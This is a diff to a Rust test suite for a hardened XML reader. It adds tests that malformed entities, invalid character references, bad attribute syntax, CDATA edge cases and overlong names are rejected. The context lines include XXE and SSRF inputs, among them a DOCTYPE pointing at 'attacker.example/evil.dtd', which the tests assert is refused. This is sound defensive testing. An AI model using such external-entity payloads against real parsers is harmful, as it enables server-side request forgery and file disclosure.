@@ -1,4 +1,4 @@
-//! Adversarial tests for the secure XML reader.
+//! Adversarial and conformance tests for the secure XML reader.
 
 use super::*;
 
@@ -26,12 +26,38 @@ fn xxe_is_refused() {
     assert_eq!(check(xxe), Err(XmlError::DoctypeForbidden));
     let ssrf = r#"<!DOCTYPE r SYSTEM "http://attacker.example/evil.dtd"><r/>"#;
     assert_eq!(check(ssrf), Err(XmlError::DoctypeForbidden));
+    assert_eq!(check("<!doctype r><r/>"), Err(XmlError::DoctypeForbidden));
+    assert_eq!(check("<!ENTITY x '1'><r/>"), Err(XmlError::DoctypeForbidden));
 }
 
 #[test]
 fn undeclared_entities_are_refused_even_without_doctype() {
     assert!(matches!(check("<r>&evil;</r>"), Err(XmlError::UndefinedEntity(_))));
-    assert!(check(r#"<r a="&evil;"/>"#).is_err());
+    assert!(matches!(check(r#"<r a="&evil;"/>"#), Err(XmlError::UndefinedEntity(_))));
+}
+
+#[test]
+fn dangling_ampersands_are_refused_in_text_and_attrs() {
+    for bad in [
+        "<r>a & b</r>",
+        "<r>a&</r>",
+        "<r>&;</r>",
+        "<r>&#;</r>",
+        "<r>&#x;</r>",
+        "<r>&foo</r>",
+        "<r>&#65</r>",
+        "<r>&#x41</r>",
+        "<r>&#12a;</r>",
+        "<r>&#x1g;</r>",
+        "<r>&#X41;</r>",
+        r#"<r a="x & y"/>"#,
+        r#"<r a="x&"/>"#,
+        r#"<r a="&;"/>"#,
+        r#"<r a="&#;"/>"#,
+        r#"<r a="&foo"/>"#,
+    ] {
+        assert!(matches!(check(bad), Err(XmlError::Malformed(_))), "{bad}");
+    }
 }
 
 #[test]
@@ -42,7 +68,7 @@ fn predefined_entities_and_char_refs_are_fine() {
     let mut text = String::new();
     while let Some(item) = r.next_item().unwrap() {
         push_text(&item.event, &mut text);
-        if let Event::Start(e) = &item.event {
+        if let XmlEvent::Start(e) = &item.event {
             assert_eq!(attr(e, "a").as_deref(), Some("<A"));
         }
     }
@@ -51,8 +77,106 @@ fn predefined_entities_and_char_refs_are_fine() {
 
 #[test]
 fn invalid_char_ref_is_refused() {
-    assert!(check("<r>&#0;</r>").is_err());
-    assert!(check("<r>&#xD800;</r>").is_err());
+    for bad in [
+        "<r>&#0;</r>",
+        "<r>&#1;</r>",
+        "<r>&#11;</r>",
+        "<r>&#31;</r>",
+        "<r>&#xD800;</r>",
+        "<r>&#xDFFF;</r>",
+        "<r>&#xFFFE;</r>",
+        "<r>&#xFFFF;</r>",
+        "<r>&#x110000;</r>",
+        "<r>&#1114112;</r>",
+        "<r>&#99999999999999999999;</r>",
+        r#"<r a="&#0;"/>"#,
+        r#"<r a="&#xD800;"/>"#,
+        r#"<r a="&#x110000;"/>"#,
+        r#"<r a="&#xFFFE;"/>"#,
+    ] {
+        assert!(matches!(check(bad), Err(XmlError::Malformed(_))), "{bad}");
+    }
+    assert!(check("<r>&#9;&#10;&#13;&#1055;&#x420;&#x10FFFF;</r>").is_ok());
+    let mut out = String::new();
+    unescape_into("&#1055;&#x420;", &mut out).unwrap();
+    assert_eq!(out, "ПР");
+}
+
+#[test]
+fn attribute_whitespace_normalization_and_char_refs() {
+    let src = "<r a=\"x\r\ny\tz\nw\rv\" b=\"x&#10;y&#9;z&#13;w\" c=\"&#13;&#10;\"/>";
+    let mut r = SecureXmlReader::new(src, XmlLimits::default()).unwrap();
+    let e = element(&mut r);
+    assert_eq!(attr(&e, "a").as_deref(), Some("x y z w v"));
+    assert_eq!(attr(&e, "b").as_deref(), Some("x\ny\tz\rw"));
+    assert_eq!(attr(&e, "c").as_deref(), Some("\r\n"));
+}
+
+#[test]
+fn cdata_and_cdata_end_marker_in_text() {
+    let src = r#"<r><![CDATA[a < b &evil; &#0;]]>]]&gt;</r>"#;
+    let mut r = SecureXmlReader::new(src, XmlLimits::default()).unwrap();
+    let mut text = String::new();
+    let mut saw_cdata = false;
+    while let Some(item) = r.next_item().unwrap() {
+        if let XmlEvent::CData(c) = item.event {
+            assert_eq!(c, "a < b &evil; &#0;");
+            saw_cdata = true;
+        }
+        push_text(&item.event, &mut text);
+    }
+    assert!(saw_cdata);
+    assert_eq!(text, "a < b &evil; &#0;]]>");
+
+    assert!(matches!(check("<r>]]></r>"), Err(XmlError::Malformed(_))));
+    assert!(matches!(check("<r>a]]>b</r>"), Err(XmlError::Malformed(_))));
+    assert!(check("<r>a]]b]</r>").is_ok());
+    assert!(matches!(check("<r><![CDATA[unclosed"), Err(XmlError::Malformed(_))));
+    assert!(matches!(check("<![CDATA[x]]><r/>"), Err(XmlError::Malformed(_))));
+}
+
+#[test]
+fn comments_and_processing_instructions() {
+    let src = "<?xml version=\"1.0\"?><?xml-stylesheet type=\"text/xsl\"?><!-- a -- b --><r><?pi data?><?empty?><!--c--></r>";
+    let mut r = SecureXmlReader::new(src, XmlLimits::default()).unwrap();
+    let mut pis = Vec::new();
+    let mut comments = Vec::new();
+    let mut decls = Vec::new();
+    let mut rebuilt = String::new();
+    while let Some(item) = r.next_item().unwrap() {
+        rebuilt.push_str(src.get(item.span.clone()).unwrap());
+        match item.event {
+            XmlEvent::PI(pi) => pis.push((pi.target(), pi.content())),
+            XmlEvent::Comment(c) => comments.push(c),
+            XmlEvent::Decl(d) => decls.push(d),
+            _ => {}
+        }
+    }
+    assert_eq!(rebuilt, src);
+    assert_eq!(decls, [" version=\"1.0\""]);
+    assert_eq!(pis, [("xml-stylesheet", "type=\"text/xsl\""), ("pi", "data"), ("empty", "")]);
+    assert_eq!(comments, [" a -- b ", "c"]);
+
+    assert!(matches!(check("<?<r/>"), Err(XmlError::Malformed(_))));
+    assert!(matches!(check("<?pi<r/>"), Err(XmlError::Malformed(_))));
+    assert!(matches!(check("<?pi?><r/><?"), Err(XmlError::Malformed(_))));
+    assert!(matches!(check("<!-- unclosed<r/>"), Err(XmlError::Malformed(_))));
+}
+
+#[test]
+fn attribute_syntax_and_name_length_are_enforced() {
+    assert!(matches!(check(r#"<r a="x<y"/>"#), Err(XmlError::Malformed(_))));
+    assert!(matches!(check(r#"<r a="1"b="2"/>"#), Err(XmlError::Malformed(_))));
+    assert!(matches!(check(r#"<r a=1/>"#), Err(XmlError::Malformed(_))));
+    assert!(matches!(check(r#"<r a="1'/>"#), Err(XmlError::Malformed(_))));
+    assert!(matches!(check(r#"<r a/>"#), Err(XmlError::Malformed(_))));
+    assert!(matches!(check(r#"<r/ >"#), Err(XmlError::Malformed(_))));
+    assert!(check(r#"<r a="x>y" b = 'z'/>"#).is_ok());
+
+    let limits = XmlLimits { max_name_len: 3, ..XmlLimits::default() };
+    assert_eq!(validate_document("<abcd/>", limits), Err(XmlError::NameTooLong));
+    assert_eq!(validate_document(r#"<r abcd="1"/>"#, limits), Err(XmlError::NameTooLong));
+    assert!(validate_document(r#"<abc xyz="123456"/>"#, limits).is_ok());
 }
 
 #[test]
@@ -99,7 +223,7 @@ fn names_are_split_at_the_last_colon() {
     let mut reader = SecureXmlReader::new(r#"<w:p><a:b:c/></w:p>"#, XmlLimits::default()).unwrap();
     let mut locals = Vec::new();
     while let Some(item) = reader.next_item().unwrap() {
-        if let Event::Start(e) | Event::Empty(e) = &item.event {
+        if let XmlEvent::Start(e) | XmlEvent::Empty(e) = &item.event {
             locals.push(local_name(e).to_owned());
         }
     }
@@ -123,6 +247,7 @@ fn single_root_rule() {
 fn mismatched_tags_are_malformed() {
     assert!(matches!(check("<a><b></a></b>"), Err(XmlError::Malformed(_))));
     assert!(matches!(check("<a>"), Err(XmlError::Malformed(_))));
+    assert!(matches!(check("</a>"), Err(XmlError::Malformed(_))));
 }
 
 #[test]
@@ -168,12 +293,20 @@ fn local_names_and_attrs() {
     let src = r#"<w:r xmlns:w="urn:w" w:val="X" r:id="rId1"/>"#;
     let mut r = SecureXmlReader::new(src, XmlLimits::default()).unwrap();
     let item = r.next_item().unwrap().unwrap();
-    let Event::Empty(e) = &item.event else { panic!("expected empty element") };
+    let XmlEvent::Empty(e) = &item.event else { panic!("expected empty element") };
     assert_eq!(local_name(e), "r");
     assert_eq!(attr(e, "val").as_deref(), Some("X"));
     assert_eq!(attr_q(e, "r:id").as_deref(), Some("rId1"));
     assert_eq!(attrs(e).len(), 3);
     assert_eq!(escape("<a&'\">"), "&lt;a&amp;&apos;&quot;&gt;");
+}
+
+#[test]
+fn byte_exact_rewrite_roundtrip_with_mixed_markup() {
+    let src = "<?xml version=\"1.0\"?>\n<!-- lead -->\n<w:doc xmlns:w='urn:w' a=\"1&amp;2\" b='x\"y'><w:p><![CDATA[<raw>&x;]]><?pi k=v?><!-- mid -->text &lt;ok&gt;</w:p><w:empty attr=\"a&#10;b\"/></w:doc>\n";
+    let out =
+        rewrite::rewrite(src, XmlLimits::default(), |_, _| Ok(rewrite::Action::Keep)).unwrap();
+    assert_eq!(out, src);
 }
 
 fn utf16_bytes(text: &str, bom: Option<[u8; 2]>, big_endian: bool) -> Vec<u8> {
@@ -304,9 +437,9 @@ fn many_attributes_with_a_duplicate_at_the_end_are_found() {
     assert!(check(&format!("<r{distinct}/>")).is_ok());
 }
 
-fn element<'a>(r: &mut SecureXmlReader<'a>) -> BytesStart<'a> {
+fn element<'a>(r: &mut SecureXmlReader<'a>) -> StartTag<'a> {
     match r.next_item().unwrap().unwrap().event {
-        Event::Start(e) | Event::Empty(e) => e,
+        XmlEvent::Start(e) | XmlEvent::Empty(e) => e,
         other => panic!("unexpected event {other:?}"),
     }
 }
